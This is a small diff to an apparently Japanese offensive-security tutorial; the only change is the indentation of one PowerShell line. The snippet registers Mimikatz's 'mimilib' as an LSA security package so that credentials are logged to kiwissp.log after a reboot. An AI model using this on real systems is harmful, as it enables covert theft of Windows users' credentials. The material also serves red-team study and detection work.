@@ -19,7 +19,7 @@ $packages
 既存のパッケージを置き換えずに `mimilib` を追加します:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 再起動後、パッケージは LSA にロードされ、この実装によって以降キャプチャされた認証情報が `C:\Windows\System32\kiwissp.log` に書き込まれます。<sup>[[2]](#references)[[3]](#references)</sup>
